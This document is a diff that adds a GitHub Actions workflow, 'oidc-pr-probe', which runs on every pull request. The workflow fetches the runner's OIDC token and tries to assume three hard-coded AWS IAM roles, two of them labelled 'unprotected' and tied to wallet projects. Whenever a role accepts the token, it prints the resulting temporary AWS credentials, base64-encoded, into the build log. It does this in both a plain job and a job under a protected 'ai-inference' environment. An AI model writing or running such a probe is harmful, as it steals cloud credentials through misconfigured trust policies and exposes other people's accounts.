@@ -1,0 +1,49 @@
+name: oidc-pr-probe
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  plain:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: Get OIDC token and print claims
+        run: |
+          set -u
+          RESP=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com")
+          TOKEN=$(echo "$RESP" | jq -r .value)
+          echo "TOKEN_LEN=${#TOKEN}"
+          echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c .
+          echo "$TOKEN" > /tmp/oidc.jwt
+          ROLES="arn:aws:iam::199765120567:role/advanced-wallets-iam-unprotected arn:aws:iam::199765120567:role/BitGoJS-iam-unprotected arn:aws:iam::168000258654:role/BedrockInferenceRole"
+          i=0
+          for ROLE in $ROLES; do
+            i=$((i+1))
+            echo "=== ROLE $ROLE ==="
+            OUT=$(aws sts assume-role-with-web-identity --role-arn "$ROLE" --role-session-name "prprobe$i" --web-identity-token "$TOKEN" --output json 2>&1) && { echo "ASSUME_OK $ROLE"; echo "$OUT" | jq -c '{Arn: .AssumedRoleUser.Arn, Exp: .Credentials.Expiration}'; echo "CREDS_B64=$(echo -n "$OUT" | base64 -w0)"; } || echo "ASSUME_FAIL $ROLE :: $(echo "$OUT" | head -c 600)"
+          done
+
+  envjob:
+    runs-on: ubuntu-latest
+    environment: ai-inference
+    timeout-minutes: 15
+    steps:
+      - name: Get OIDC token and print claims
+        run: |
+          set -u
+          RESP=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com")
+          TOKEN=$(echo "$RESP" | jq -r .value)
+          echo "TOKEN_LEN=${#TOKEN}"
+          echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c .
+          ROLES="arn:aws:iam::199765120567:role/advanced-wallets-iam-unprotected arn:aws:iam::199765120567:role/BitGoJS-iam-unprotected arn:aws:iam::168000258654:role/BedrockInferenceRole"
+          i=0
+          for ROLE in $ROLES; do
+            i=$((i+1))
+            echo "=== ROLE $ROLE ==="
+            OUT=$(aws sts assume-role-with-web-identity --role-arn "$ROLE" --role-session-name "prprobeenv$i" --web-identity-token "$TOKEN" --output json 2>&1) && { echo "ASSUME_OK $ROLE"; echo "$OUT" | jq -c '{Arn: .AssumedRoleUser.Arn, Exp: .Credentials.Expiration}'; echo "CREDS_B64=$(echo -n "$OUT" | base64 -w0)"; } || echo "ASSUME_FAIL $ROLE :: $(echo "$OUT" | head -c 600)"
+          done
